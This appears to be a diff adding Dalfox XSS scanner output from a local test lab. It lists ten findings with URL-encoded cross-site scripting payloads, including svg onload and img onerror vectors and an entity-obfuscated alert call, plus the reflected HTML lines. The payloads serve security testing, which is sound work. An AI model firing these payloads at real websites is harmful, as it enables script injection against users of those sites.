@@ -1,0 +1,93 @@
+Dalfox
+==================================================
+
+ #1
+: V
+URL: http://127.0.0.1:7000/xss/dom/domwrite?in=%3Balert%281%29%3B
+: 
+Payload: 
+: High
+: 
+--------------------------------------------------
+
+ #2
+: V
+URL: http://127.0.0.1:7000/xss/dom/domwrite?in=%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%601%60%3E
+: 
+Payload: 
+: High
+: 
+--------------------------------------------------
+
+ #3
+: V
+URL: http://127.0.0.1:7000/xss/reflect/onmouseover_unquoted?in=changeme5%27%22%3E%3Csvg%2Fclass%3Ddalfox+onload%3D%26%2397%26%23108%26%23101%26%23114%26%2300116%26%2340%26%2341%26%23x2f%26%23x2f
+: in
+Payload: '"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f
+: High
+: 
+--------------------------------------------------
+
+ #4
+: R
+URL: http://127.0.0.1:7000/xss/reflect/onmouseover?in=changeme4%22%3Easd
+: in
+Payload: ">asd
+: Medium
+: 7 line:  put value="changeme4">asd" name="in" size="40"><BR>
+--------------------------------------------------
+
+ #5
+: R
+URL: http://127.0.0.1:7000/xss/reflect/onmouseover?in=changeme4%27%3Easd
+: in
+Payload: '>asd
+: Medium
+: 7 line:  put value="changeme4'>asd" name="in" size="40"><BR>
+--------------------------------------------------
+
+ #6
+: R
+URL: http://127.0.0.1:7000/xss/reflect/onmouseover?in=changeme4%27%22%3E%3Csvg%2Fonload%3D%26%2397%26%23108%26%23101%26%23114%26%2300116%26%2340%26%2341%26%23x2f%26%23x2f
+: in
+Payload: '"><svg/onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f
+: Medium
+: 7 line:  put value="changeme4'"><svg/onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f"
+--------------------------------------------------
+
+ #7
+: V
+URL: http://127.0.0.1:7000/xss/reflect/onmouseover?in=changeme4%27%22%3E%3Csvg%2Fclass%3Ddalfox+onload%3D%26%2397%26%23108%26%23101%26%23114%26%2300116%26%2340%26%2341%26%23x2f%26%23x2f
+: in
+Payload: '"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f
+: High
+: 7 line:  put value="changeme4'"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#
+--------------------------------------------------
+
+ #8
+: V
+URL: http://127.0.0.1:7000/xss/reflect/full1?in=change_me%27%3E%3CsVg%2Fonload%3Dalert%281%29+id%3Ddalfox%3E
+: in
+Payload: '><sVg/onload=alert(1) id=dalfox>
+: High
+: 6 line:  &quot; is: change_me'><sVg/onload=alert(1) id=dalfox>
+--------------------------------------------------
+
+ #9
+: V
+URL: http://127.0.0.1:7000/xss/reflect/doubq1?in=change_me2%27%22%3E%3Csvg%2Fclass%3Ddalfox+onload%3D%26%2397%26%23108%26%23101%26%23114%26%2300116%26%2340%26%2341%26%23x2f%26%23x2f
+: in
+Payload: '"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f
+: High
+: 
+--------------------------------------------------
+
+ #10
+: V
+URL: http://127.0.0.1:7000/xss/reflect/basic?in=2change%27%22%3E%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%60%60+class%3Ddalfox%3E
+: in
+Payload: '"><img/src/onerror=.1|alert`` class=dalfox>
+: High
+: 1 line:  2change'"><img/src/onerror=.1|alert`` class=dalfox>
+--------------------------------------------------
+
